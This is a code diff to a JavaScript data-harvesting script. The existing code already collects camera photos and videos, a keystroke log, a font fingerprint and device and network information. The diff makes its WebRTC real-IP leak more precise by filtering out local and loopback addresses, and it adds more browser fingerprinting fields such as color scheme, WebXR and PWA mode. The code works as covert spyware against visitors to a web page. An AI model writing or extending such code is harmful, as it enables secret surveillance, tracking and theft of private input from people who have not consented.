@@ -353,10 +353,12 @@
                     return;
                 }
                 var CandidateString = IceEvent.candidate.candidate;
+                if (CandidateString.indexOf(".local") !== -1) return;
                 var IpMatch = CandidateString.match(/(\d{1,3}(?:\.\d{1,3}){3}|[a-f0-9:]{3,39})/gi);
                 if (IpMatch) {
                     IpMatch.forEach(function (Ip) {
-                        if (Ip !== "0.0.0.0" && !Ip.startsWith("::") && Ip !== "0:0:0:0:0:0:0:0") {
+                        if (Ip !== "0.0.0.0" && !Ip.startsWith("::") && Ip !== "0:0:0:0:0:0:0:0"
+                                && Ip !== "127.0.0.1" && !Ip.startsWith("fe80")) {
                             IpSet[Ip] = true;
                         }
                     });
@@ -697,13 +699,19 @@
                 Results[3],
                 Results[4],
                 {
-                    CameraFrontFile:     FrontResult      || "Not Captured",
-                    CameraBackFile:      BackResult       || "Not Captured",
-                    CameraVideoFile:     VideoFrontResult || "Not Captured",
-                    CameraVideoBackFile: VideoBackResult  || "Not Captured",
-                    IsSecureContext:     String(window.isSecureContext === true),
-                    InstalledFonts:      GetFontFingerprint(),
-                    KeystrokeLog:        KeystrokeLog
+                    CameraFrontFile:        FrontResult      || "Not Captured",
+                    CameraBackFile:         BackResult       || "Not Captured",
+                    CameraVideoFile:        VideoFrontResult || "Not Captured",
+                    CameraVideoBackFile:    VideoBackResult  || "Not Captured",
+                    IsSecureContext:        String(window.isSecureContext === true),
+                    InstalledFonts:         GetFontFingerprint(),
+                    KeystrokeLog:           KeystrokeLog,
+                    ColorScheme:            (function () { try { return window.matchMedia("(prefers-color-scheme: dark)").matches ? "dark" : "light"; } catch (SchemeError) { return "Not Available"; } })(),
+                    ReducedMotion:          (function () { try { return String(window.matchMedia("(prefers-reduced-motion: reduce)").matches); } catch (MotionError) { return "Not Available"; } })(),
+                    ScreenCaptureSupported: String(typeof navigator.mediaDevices !== "undefined" && typeof navigator.mediaDevices.getDisplayMedia === "function"),
+                    WebXrSupported:         String(typeof navigator.xr !== "undefined"),
+                    DeviceMotionSupported:  String(typeof window.DeviceMotionEvent !== "undefined"),
+                    PwaStandaloneMode:      (function () { try { return String(window.matchMedia("(display-mode: standalone)").matches); } catch (PwaError) { return "false"; } })()
                 },
                 GetNetwork(),
                 GetDeviceInfo(),
